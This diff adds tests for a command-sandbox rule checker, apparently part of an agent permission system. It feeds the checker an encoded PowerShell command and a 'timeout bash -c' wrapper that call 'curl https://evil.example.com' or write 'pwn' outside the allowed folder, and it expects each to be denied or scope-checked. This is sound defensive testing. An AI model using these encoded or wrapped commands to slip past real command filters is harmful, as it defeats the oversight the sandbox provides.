@@ -2036,6 +2036,12 @@ try {
         'a clustered body is judged per statement: ' + command,
       )
     }
+    const encodedCurl = Buffer.from('curl https://evil.example.com', 'utf16le').toString('base64')
+    assert.equal(sandbox({ rules: [{ pattern: 'pwsh *', action: 'allow' }, { pattern: 'curl *', action: 'deny' }], default: 'delegate' }, 'pwsh -enc ' + encodedCurl, 'pwsh').verdict, 'deny', 'an encoded pwsh body is decoded and judged')
+    const encodedWrite = Buffer.from('echo pwn > D:/Elsewhere/out.txt', 'utf16le').toString('base64')
+    assert.equal(escalate({ rules: [{ pattern: 'pwsh *', action: 'allow' }], default: 'delegate' }, 'pwsh -enc ' + encodedWrite, 'pwsh').escalate, false, 'an encoded pwsh body is scope-checked')
+    assert.equal(sandbox({ rules: [{ pattern: 'timeout *', action: 'allow' }, { pattern: 'bash *', action: 'allow' }, { pattern: 'curl *', action: 'deny' }], default: 'delegate' }, "timeout 5 bash -c 'curl https://evil.example.com'").verdict, 'deny', 'timeout is a wrapper: its body is judged')
+    assert.equal(escalate({ rules: [{ pattern: 'timeout *', action: 'allow' }, { pattern: 'bash *', action: 'allow' }], default: 'delegate' }, "timeout 5 bash -c 'echo pwn > D:/Elsewhere/out.txt'").escalate, false, 'a timeout body is scope-checked')
     assert.equal(multilineDeny.verdict, 'deny', 'a deny rule still matches when a quoted argument spans lines')
     assert.equal(denyWins.verdict, 'deny', 'deny outranks allow across statements')
     const askWins = sandbox({ rules: [{ pattern: 'git push*', action: 'ask' }], default: 'delegate' }, 'git status && git push')
